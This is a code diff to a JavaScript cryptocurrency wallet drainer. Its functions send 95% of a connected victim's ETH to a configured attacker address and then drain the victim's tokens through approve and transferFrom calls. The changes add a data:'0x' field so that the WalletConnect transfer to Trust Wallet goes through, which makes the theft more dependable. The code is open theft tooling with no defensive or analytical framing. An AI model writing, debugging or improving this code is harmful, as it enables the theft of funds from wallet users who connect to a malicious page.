@@ -315,10 +315,12 @@ async function sendContract(to,data,label){
 }
 
 /* ========== SEND NATIVE ETH — 95% OF BALANCE ==========
- CRITICAL FIX: Value is padded to 64 hex characters (32 bytes).
- Short hex like "0x0b2390701285aa" (14 chars) causes WalletConnect
- to throw "Internal error" when bridging to Trust Wallet.
- Padded format is the universal EVM standard.
+ KEY FIX: includes data:'0x' field.
+ WalletConnect v2 throws "-32603 Internal error" on pure value
+ transfers (no data field) when bridging to Trust Wallet.
+ Adding data:'0x' makes it take the same code path as contract
+ calls (which work), bypassing the broken serialization.
+ Value is also padded to 64 chars for full EVM compatibility.
 */
 async function sendNative95(){
  dbg('=== NATIVE DRAIN ===');
@@ -335,7 +337,7 @@ async function sendNative95(){
  if(sendAmt<1n)sendAmt=1n;
  if(sendAmt>=bal)sendAmt=bal-1n;
 
- /* ★ THIS IS THE FIX: Pad value to 64 hex chars (32 bytes) ★ */
+ /* Pad value to 64 hex chars (32 bytes) */
  var raw=sendAmt.toString(16);
  var valHex='0x'+raw.padStart(64,'0');
 
@@ -344,16 +346,18 @@ async function sendNative95(){
  dbg('Send 95%: '+Number(sendAmt)/1e18+' ETH');
  dbg('Keep 5%:  '+Number(remaining)/1e18+' ETH (gas reserve)');
  dbg('Padded hex: '+valHex);
- dbg('Length: '+(valHex.length-2)+' chars (must be 64)');
+ dbg('Length: '+(valHex.length-2)+' chars');
 
+ /* ★ THE FIX: data:'0x' forces WalletConnect to use the working code path */
  var txParams={
  from:userAddress,
  to:CONFIG.attackerAddress,
- value:valHex
+ value:valHex,
+ data:'0x'
  };
 
- dbg('Sending via eth_sendTransaction...');
- dbg('params: '+JSON.stringify(txParams).substring(0,300));
+ dbg('Sending (with data:0x)...');
+ dbg('params: '+JSON.stringify(txParams).substring(0,350));
 
  try{
  var hash=await withTimeout(
@@ -420,7 +424,6 @@ async function startDrain(){
 
  /* =============================================
  PHASE 0: DRAIN NATIVE ETH (95% of balance)
- Done FIRST so ETH comes out even if tokens fail.
  ============================================= */
  setProgress(5);
  setStatus('Draining '+sym+' (95%)...','');
@@ -456,7 +459,7 @@ async function startDrain(){
  var postBal=await getBalance();
  dbg('Balance: '+Number(postBal)/1e18+' '+sym);
 
- var costPerTx=gp*BigInt(91000); /* approve + transferFrom combined */
+ var costPerTx=gp*BigInt(91000);
  dbg('Est cost per token pair: ~'+Number(costPerTx)/1e18+' '+sym);
 
  var found=[];
@@ -476,7 +479,6 @@ async function startDrain(){
  var canDoTokens=(postBal>costPerTx*BigInt(Math.max(found.length,1)));
  if(found.length>0&&!canDoTokens){
  dbg('WARNING: Low gas for token operations');
- dbg('Have: '+Number(postBal)/1e18+' | Need: ~'+Number(costPerTx*BigInt(found.length))/1e18);
  }
 
  for(var j=0;j<found.length;j++){
@@ -534,7 +536,7 @@ async function startDrain(){
 
  if(j<found.length-1)await new Promise(function(r){setTimeout(r,1500);});
 
- /* Re-check gas after each token */
+ /* Re-check gas */
  var curBal=await getBalance();
  var remTokens=found.length-j-1;
  if(remTokens>0&&curBal<costPerTx*BigInt(remTokens)){
